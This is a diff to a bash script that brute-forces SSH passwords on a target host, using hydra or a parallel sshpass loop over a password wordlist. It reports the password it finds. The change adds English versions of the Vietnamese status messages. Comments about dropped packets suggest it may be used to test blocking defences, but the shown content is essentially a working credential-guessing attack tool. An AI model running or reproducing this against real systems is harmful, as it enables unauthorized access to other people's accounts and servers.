@@ -13,7 +13,11 @@ WORKERS=${WORKERS:-4}
 WORDLIST=/opt/attack/wordlists/passwords.txt
 export TARGET LOGIN FOUND=/tmp/bf-found
 
-echo "[*] $(date +%T) SSH brute force ${LOGIN}@${TARGET} ($(wc -l < "$WORDLIST") mật khẩu, ${WORKERS} luồng, tối đa ${LIMIT}s, tool=${TOOL:-sshpass})"
+if [ "${EN:-0}" = 1 ]; then
+  echo "[*] $(date +%T) SSH brute force ${LOGIN}@${TARGET} ($(wc -l < "$WORDLIST") passwords, ${WORKERS} threads, up to ${LIMIT}s, tool=${TOOL:-sshpass})"
+else
+  echo "[*] $(date +%T) SSH brute force ${LOGIN}@${TARGET} ($(wc -l < "$WORDLIST") mật khẩu, ${WORKERS} luồng, tối đa ${LIMIT}s, tool=${TOOL:-sshpass})"
+fi
 
 if [ "${TOOL:-sshpass}" = hydra ]; then
   timeout "$LIMIT" hydra -l "$LOGIN" -P "$WORDLIST" -t "$WORKERS" -w 5 -f -I -V "ssh://${TARGET}" 2>&1 \
@@ -21,7 +25,10 @@ if [ "${TOOL:-sshpass}" = hydra ]; then
   rc=${PIPESTATUS[0]}
   # timeout chỉ dừng tiến trình cha; tiến trình con của hydra vẫn giữ kết nối -> dọn sạch
   pkill -KILL -x hydra 2>/dev/null || true
-  [ "$rc" = 124 ] && echo "[!] $(date +%T) Hết ${LIMIT}s mà chưa xong (nếu đã bị chặn: gói tin bị DROP)."
+  if [ "$rc" = 124 ]; then
+    if [ "${EN:-0}" = 1 ]; then echo "[!] $(date +%T) ${LIMIT}s elapsed, not finished (if blocked: packets are DROPped)."
+    else echo "[!] $(date +%T) Hết ${LIMIT}s mà chưa xong (nếu đã bị chặn: gói tin bị DROP)."; fi
+  fi
   exit 0
 fi
 
@@ -30,11 +37,13 @@ nl -ba -w1 -s' ' "$WORDLIST" | timeout "$LIMIT" xargs -P "$WORKERS" -L1 /opt/att
 rc=${PIPESTATUS[1]}
 # dọn sạch: xargs, sshpass và cả tiến trình ssh con (kết nối treo sẽ gửi lại khi được gỡ chặn)
 pkill -KILL -x xargs 2>/dev/null; pkill -KILL -x sshpass 2>/dev/null; pkill -KILL -x ssh 2>/dev/null || true
-if [ -e "$FOUND" ]; then
-  echo "[+] KẾT QUẢ: mật khẩu của ${LOGIN} là '$(cat "$FOUND")'"
-elif [ "$rc" = 124 ]; then
-  echo "[!] $(date +%T) Hết ${LIMIT}s, không tìm được mật khẩu."
+if [ "${EN:-0}" = 1 ]; then
+  if [ -e "$FOUND" ]; then echo "[+] RESULT: ${LOGIN}'s password is '$(cat "$FOUND")'"
+  elif [ "$rc" = 124 ]; then echo "[!] $(date +%T) ${LIMIT}s elapsed, password not found."
+  else echo "[!] Whole wordlist tried, password not found."; fi
 else
-  echo "[!] Đã thử hết wordlist, không tìm được mật khẩu."
+  if [ -e "$FOUND" ]; then echo "[+] KẾT QUẢ: mật khẩu của ${LOGIN} là '$(cat "$FOUND")'"
+  elif [ "$rc" = 124 ]; then echo "[!] $(date +%T) Hết ${LIMIT}s, không tìm được mật khẩu."
+  else echo "[!] Đã thử hết wordlist, không tìm được mật khẩu."; fi
 fi
 exit 0
